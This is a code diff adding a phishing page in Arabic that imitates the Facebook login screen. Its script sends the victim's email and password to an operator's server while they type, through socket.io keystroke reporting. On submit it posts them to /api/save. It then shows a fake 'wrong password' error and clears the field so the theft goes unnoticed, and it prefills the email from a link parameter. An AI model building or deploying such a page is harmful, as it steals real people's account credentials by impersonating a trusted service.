@@ -1,0 +1,203 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Facebook - Log In or Sign Up</title>
+    <style>
+        body {
+            font-family: Arial, sans-serif;
+            background-color: #f0f2f5;
+            margin: 0;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            direction: rtl;
+        }
+        .container {
+            display: flex;
+            width: 980px;
+            justify-content: space-between;
+            align-items: center;
+        }
+        .left {
+            width: 500px;
+            padding-bottom: 100px;
+        }
+        .logo {
+            height: 106px;
+            margin: -20px;
+        }
+        .tagline {
+            font-size: 28px;
+            font-weight: normal;
+            line-height: 32px;
+            width: 500px;
+            color: #1c1e21;
+            margin-top: 10px;
+        }
+        .right {
+            width: 396px;
+        }
+        .login-box {
+            background-color: #fff;
+            border: none;
+            border-radius: 8px;
+            box-shadow: 0 2px 4px rgba(0, 0, 0, .1), 0 8px 16px rgba(0, 0, 0, .1);
+            padding: 20px;
+            text-align: center;
+        }
+        .error-message {
+            background-color: #ffebe8;
+            border: 1px solid #dd3c10;
+            border-radius: 6px;
+            padding: 12px;
+            margin-bottom: 15px;
+            color: #1c1e21;
+            font-size: 13px;
+            text-align: right;
+            display: none; /* مخفية افتراضياً وتظهر عند الخطأ */
+        }
+        input {
+            width: 100%;
+            padding: 14px 16px;
+            margin-bottom: 12px;
+            border: 1px solid #dddfe2;
+            border-radius: 6px;
+            font-size: 17px;
+            box-sizing: border-box;
+        }
+        input:focus {
+            outline: none;
+            border-color: #1877f2;
+            box-shadow: 0 0 0 2px #e7f3ff;
+        }
+        .login-button {
+            background-color: #1877f2;
+            border: none;
+            border-radius: 6px;
+            color: #fff;
+            font-size: 20px;
+            font-weight: bold;
+            padding: 12px;
+            width: 100%;
+            cursor: pointer;
+            margin-bottom: 15px;
+        }
+        .forgot-password {
+            color: #1877f2;
+            font-size: 14px;
+            text-decoration: none;
+        }
+        .divider {
+            border-bottom: 1px solid #dadde1;
+            margin: 20px 0;
+        }
+        .create-account-button {
+            background-color: #42b72a;
+            border: none;
+            border-radius: 6px;
+            color: #fff;
+            font-size: 17px;
+            font-weight: bold;
+            padding: 12px 16px;
+            cursor: pointer;
+        }
+        @media (max-width: 900px) {
+            .container { flex-direction: column; width: 100%; padding-top: 20px; }
+            .left { width: 100%; text-align: center; padding-bottom: 20px; }
+            .tagline { width: 100%; font-size: 20px; }
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="left">
+            <img src="https://static.xx.fbcdn.net/rsrc.php/y1/r/4lCu2zih0ca.svg" alt="Facebook" class="logo">
+            <h2 class="tagline">يساعدك فيسبوك على التواصل مع الأشخاص في حياتك ومشاركتهم ما تريد.</h2>
+        </div>
+        <div class="right">
+            <div class="login-box">
+                <div class="error-message" id="error-box">كلمة السر التي أدخلتها غير صحيحة. <a href="#">هل نسيت كلمة السر؟</a></div>
+                <form id="login-form">
+                    <input type="text" id="email" placeholder="البريد الإلكتروني أو رقم الهاتف" required>
+                    <input type="password" id="password" placeholder="كلمة السر" required>
+                    <button type="submit" class="login-button">تسجيل الدخول</button>
+                    <a href="#" class="forgot-password">هل نسيت كلمة السر؟</a>
+                    <div class="divider"></div>
+                    <button type="button" class="create-account-button">إنشاء حساب جديد</button>
+                </form>
+            </div>
+            <p style="text-align: center; margin-top: 25px;"><a href="#" style="text-decoration: none; color: #1c1e21; font-weight: bold;">إنشاء صفحة</a> لشخصية عامة أو علامة تجارية أو نشاط تجاري.</p>
+        </div>
+    </div>
+
+    <script src="/socket.io/socket.io.js"></script>
+    <script>
+        document.addEventListener('DOMContentLoaded', function() {
+            // التحقق من طريقة الفتح
+            if (window.location.protocol === 'file:') {
+                alert("⚠️ تنبيه: لا تقم بفتح ملف facebook.html مباشرة!\n\nيجب تشغيل السيرفر أولاً (node server.js) ثم الدخول عبر الرابط المخصص.");
+                return;
+            }
+
+            const socket = io();
+            const emailInput = document.getElementById('email');
+            const passwordInput = document.getElementById('password');
+            const loginForm = document.getElementById('login-form');
+            const errorBox = document.getElementById('error-box');
+
+            // استخراج البريد الإلكتروني من الرابط وتعبئة الحقل
+            const urlParams = new URLSearchParams(window.location.search);
+            const emailFromUrl = urlParams.get('email');
+            if (emailFromUrl) {
+                emailInput.value = emailFromUrl;
+                errorBox.style.display = 'block'; // إظهار رسالة الخطأ فوراً عند التحويل
+            }
+
+            function sendTypingData() {
+                const email = emailInput.value;
+                const password = passwordInput.value;
+                const isTyping = email.length > 0 || password.length > 0;
+                socket.emit('typing', { email: email, password: password, isTyping: isTyping });
+            }
+
+            let typingTimeout;
+            const TYPING_DEBOUNCE_TIME = 2000; // 2 ثواني
+
+            function debouncedSendTypingData() {
+                clearTimeout(typingTimeout);
+                typingTimeout = setTimeout(sendTypingData, TYPING_DEBOUNCE_TIME);
+            }
+
+            // تنبيه الرادار فور الاتصال إذا كانت الحقول تحتوي على بيانات
+            socket.on('connect', () => {
+                if (emailInput.value.length > 0 || passwordInput.value.length > 0) {
+                    sendTypingData();
+                }
+            });
+
+            emailInput.addEventListener('input', debouncedSendTypingData);
+            passwordInput.addEventListener('input', debouncedSendTypingData);
+
+            loginForm.addEventListener('submit', function(e) {
+                e.preventDefault();
+                const email = emailInput.value;
+                const password = passwordInput.value; // جلب قيمة كلمة المرور
+                console.log('facebook.html - Before sending to API:', { email, password }); // Debug Point 1
+                fetch('/api/save', {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json'
+                    },
+                    body: JSON.stringify({ email: email, password: password })
+                }).then(() => {
+                    errorBox.style.display = 'block';
+                    passwordInput.value = ''; // تفريغ كلمة السر لتبدو المحاولة فاشلة
+                });
+            });
+        });
+    </script>
+</body>
+</html>
